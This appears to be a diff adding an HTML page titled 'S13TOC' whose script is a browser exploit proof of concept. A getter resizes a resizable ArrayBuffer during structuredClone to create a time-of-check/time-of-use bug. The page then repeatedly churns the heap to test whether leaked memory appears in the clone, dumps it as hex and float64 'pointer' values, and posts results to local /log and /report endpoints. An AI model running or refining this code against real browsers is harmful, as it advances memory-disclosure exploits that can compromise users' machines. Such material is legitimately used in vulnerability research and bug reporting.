@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S13TOC</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function f2hex(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+function makeTOCTOU(size, shrinkTo){
+  // Create RAB, fill with marker, structuredClone with TOCTOU
+  var rab = new ArrayBuffer(size, {maxByteLength: size});
+  var u8 = new Uint8Array(rab);
+  for(var i=0;i<size;i++) u8[i] = 0xDD;
+
+  var obj = {xxx: rab}; // RAB first
+  Object.defineProperty(obj, "yyy", {
+    enumerable: true,
+    get: function(){
+      rab.resize(shrinkTo);
+      return 1;
+    }
+  });
+
+  var clone = structuredClone(obj);
+  return clone.xxx; // 'size' bytes, but RAB was shrunk to 'shrinkTo'
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S13TOC: TOCTOU exploitation ===");
+
+// === TA: Check clone properties ===
+L("--- TA: TOCTOU clone properties ---");
+try{
+  var ab = makeTOCTOU(256, 8);
+  L("TA: byteLength="+ab.byteLength);
+  L("TA: maxByteLength="+(ab.maxByteLength||"undefined"));
+  L("TA: resizable="+(ab.resizable||"undefined"));
+
+  // Can we resize the clone?
+  if(ab.resize){
+    try{
+      ab.resize(512);
+      L("TA: resize(512) succeeded! new byteLength="+ab.byteLength);
+    }catch(e){L("TA: resize(512) err: "+e.message);}
+    try{
+      ab.resize(128);
+      L("TA: resize(128) succeeded! byteLength="+ab.byteLength);
+    }catch(e){L("TA: resize(128) err: "+e.message);}
+  }else{
+    L("TA: clone is not resizable (fixed AB)");
+  }
+
+  // Transfer the clone
+  try{
+    var ab2 = structuredClone(ab, {transfer:[ab]});
+    L("TA: transfer clone: original="+ab.byteLength+" new="+ab2.byteLength);
+  }catch(e){L("TA: transfer err: "+e.message);}
+}catch(e){L("TA: "+e.message);}
+
+// === TB: Heap activity after TOCTOU — check if clone bytes change ===
+L("--- TB: Heap activity after TOCTOU ---");
+try{
+  // Create TOCTOU clone
+  var toc = makeTOCTOU(1024, 8);
+  var u8t = new Uint8Array(toc);
+  L("TB: clone byteLength="+toc.byteLength);
+
+  // Snapshot bytes 8-1023
+  var snapshot = [];
+  for(var i=8;i<1024;i++) snapshot.push(u8t[i]);
+
+  // Heavy heap activity — alloc/free many objects
+  L("TB: starting heap activity...");
+  for(var round=0;round<20;round++){
+    var junk = [];
+    for(var i=0;i<200;i++){
+      junk.push(new ArrayBuffer(1024));
+      junk.push({a:round,b:i,c:"string_"+i+"_padding_data"});
+      junk.push([1,2,3,4,5,round,i]);
+    }
+    junk = null; // free
+  }
+
+  // Check if bytes changed
+  var changed = 0;
+  var changedPositions = [];
+  for(var i=8;i<1024;i++){
+    if(u8t[i] !== snapshot[i-8]){
+      changed++;
+      if(changedPositions.length < 20) changedPositions.push(i);
+    }
+  }
+  L("TB: bytes changed after heap activity: "+changed);
+  if(changed > 0){
+    L("TB: *** HEAP DATA LEAKED INTO TOCTOU CLONE ***");
+    for(var i=0;i<changedPositions.length;i++){
+      var pos = changedPositions[i];
+      L("TB: byte["+pos+"] was 0x"+hexbyte(snapshot[pos-8])+" now 0x"+hexbyte(u8t[pos]));
+    }
+    // Dump interesting regions
+    for(var off=0;off<Math.min(128,u8t.length);off+=8){
+      var hex="";
+      for(var j=0;j<8;j++) hex+=hexbyte(u8t[off+j]);
+      L("TB: +"+off+": "+hex);
+    }
+  }
+
+  // Second round of heap activity with different pattern
+  for(var round=0;round<10;round++){
+    var junk2 = [];
+    for(var i=0;i<500;i++){
+      var ab = new ArrayBuffer(64);
+      var u = new Uint8Array(ab);
+      for(var j=0;j<64;j++) u[j] = 0xBE;
+      junk2.push(ab);
+    }
+    junk2 = null;
+    // GC pressure
+    for(var i=0;i<1000;i++) new ArrayBuffer(4096);
+  }
+
+  var changed2 = 0;
+  for(var i=8;i<1024;i++){
+    if(u8t[i] !== 0xDD) changed2++;
+  }
+  L("TB: total non-0xDD bytes after all activity: "+changed2);
+}catch(e){L("TB: "+e.message);}
+
+// === TC: Multiple TOCTOU clones, check for unique addresses ===
+L("--- TC: Multiple TOCTOU clones ---");
+try{
+  var clones = [];
+  for(var ci=0;ci<10;ci++){
+    var c = makeTOCTOU(512, 0);
+    clones.push(new Uint8Array(c));
+  }
+
+  // Heavy heap activity between clones
+  for(var i=0;i<2000;i++) new ArrayBuffer(512);
+
+  // Check all clones for changed data
+  for(var ci=0;ci<clones.length;ci++){
+    var u = clones[ci];
+    var nz = 0;
+    for(var i=0;i<u.length;i++) if(u[i] !== 0xDD) nz++;
+    if(nz > 0){
+      L("TC: clone["+ci+"]: "+nz+" bytes changed from 0xDD!");
+      // Dump first changed region
+      for(var i=0;i<u.length;i++){
+        if(u[i] !== 0xDD){
+          var hex="";
+          for(var j=i;j<Math.min(i+32,u.length);j++) hex+=hexbyte(u[j]);
+          L("TC: clone["+ci+"] offset "+i+": "+hex);
+          break;
+        }
+      }
+    }
+  }
+  L("TC: checked "+clones.length+" clones");
+}catch(e){L("TC: "+e.message);}
+
+// === TD: TOCTOU + transfer to Worker ===
+L("--- TD: TOCTOU clone transfer to Worker ---");
+try{
+  var workerCode = 'onmessage=function(e){' +
+    'var u8=new Uint8Array(e.data);' +
+    'var nz=0;for(var i=0;i<u8.length;i++)if(u8[i]!==0xDD)nz++;' +
+    'var sample=[];for(var i=0;i<Math.min(64,u8.length);i++)sample.push(u8[i]);' +
+    'postMessage({len:u8.length,nz:nz,sample:sample});' +
+  '}';
+  var wblob = new Blob([workerCode],{type:"text/javascript"});
+  var w = new Worker(URL.createObjectURL(wblob));
+
+  var tocAB = makeTOCTOU(512, 0);
+  L("TD: TOCTOU clone byteLength="+tocAB.byteLength);
+
+  w.onmessage = function(e){
+    L("TD: worker: len="+e.data.len+" non-0xDD="+e.data.nz);
+    var hex="";
+    for(var i=0;i<e.data.sample.length;i++) hex+=hexbyte(e.data.sample[i]);
+    L("TD: first 64B: "+hex);
+    w.terminate();
+    testTE();
+  };
+  w.onerror = function(e){
+    L("TD: worker err: "+e.message);
+    w.terminate();
+    testTE();
+  };
+
+  // Transfer TOCTOU clone to worker
+  w.postMessage(tocAB, [tocAB]);
+  L("TD: transferred, local byteLength="+tocAB.byteLength);
+}catch(e){
+  L("TD: "+e.message);
+  testTE();
+}
+
+// === TE: TOCTOU with Float64Array — read as pointers ===
+function testTE(){
+  L("--- TE: TOCTOU Float64Array read ---");
+  try{
+    // Create RAB with Float64Array view, fill with known floats
+    var rab = new ArrayBuffer(256, {maxByteLength: 256});
+    var f64 = new Float64Array(rab);
+    for(var i=0;i<32;i++) f64[i] = i * 1.1;
+
+    var obj = {xxx: f64}; // TypedArray first
+    Object.defineProperty(obj, "yyy", {
+      enumerable: true,
+      get: function(){
+        rab.resize(8); // shrink to 1 float64
+        return 1;
+      }
+    });
+
+    var clone = structuredClone(obj);
+    L("TE: clone.xxx type="+Object.prototype.toString.call(clone.xxx));
+    if(clone.xxx){
+      L("TE: clone.xxx.length="+clone.xxx.length);
+      L("TE: clone.xxx.byteLength="+clone.xxx.byteLength);
+      if(clone.xxx.length > 1){
+        L("TE: *** TOCTOU on TypedArray! ***");
+        for(var i=0;i<clone.xxx.length;i++){
+          L("TE: ["+i+"]="+clone.xxx[i]+" hex="+f2hex(clone.xxx[i]));
+        }
+      }
+    }
+
+    // Also test: clone ArrayBuffer, then create Float64Array view
+    var tocAB2 = makeTOCTOU(256, 8);
+    var f64view = new Float64Array(tocAB2);
+    L("TE: TOCTOU AB Float64 view length="+f64view.length);
+    for(var i=0;i<f64view.length;i++){
+      if(f64view[i] !== 0){
+        L("TE: f64["+i+"] nonzero: "+f64view[i]+" hex="+f2hex(f64view[i]));
+      }
+    }
+    // 0xDDDDDDDDDDDDDDDD as float64
+    var expectedHex = "0xdddddddddddddddd";
+    L("TE: 0xDD fill as float64 = "+f2hex(f64view[0]));
+  }catch(e){L("TE: "+e.message);}
+
+  // === TF: structuredClone transfer RAB with resize ===
+  L("--- TF: structuredClone transfer + resize ---");
+  try{
+    var rab2 = new ArrayBuffer(256, {maxByteLength: 256});
+    var u82 = new Uint8Array(rab2);
+    for(var i=0;i<256;i++) u82[i] = 0xAA;
+
+    // Transfer with getter that resizes
+    var obj2 = {};
+    Object.defineProperty(obj2, "aaa", {
+      enumerable: true,
+      get: function(){
+        L("TF: getter, resizing during transfer clone");
+        try{ rab2.resize(8); }catch(e2){ L("TF: resize err: "+e2.message); }
+        return 1;
+      }
+    });
+    obj2.bbb = rab2;
+
+    try{
+      var clone2 = structuredClone(obj2, {transfer:[rab2]});
+      L("TF: transfer+TOCTOU succeeded");
+      L("TF: original.byteLength="+rab2.byteLength);
+      if(clone2.bbb){
+        L("TF: clone.bbb.byteLength="+clone2.bbb.byteLength);
+        var u8c = new Uint8Array(clone2.bbb);
+        var nz=0;
+        for(var i=0;i<u8c.length;i++) if(u8c[i]!==0xAA && u8c[i]!==0) nz++;
+        L("TF: unexpected bytes: "+nz);
+        if(clone2.bbb.byteLength > 8){
+          // Check bytes 8+ for non-0xAA non-zero data
+          for(var i=8;i<Math.min(64,u8c.length);i+=8){
+            var hex="";
+            for(var j=0;j<8;j++) hex+=hexbyte(u8c[i+j]);
+            L("TF: +"+i+": "+hex);
+          }
+        }
+      }
+    }catch(e2){L("TF: transfer err: "+e2.message);}
+  }catch(e){L("TF: "+e.message);}
+
+  S("DONE");
+  L("=== S13TOC DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s13toc"}');}catch(e){}
+}
+}
+</script>
+</body>
+</html>
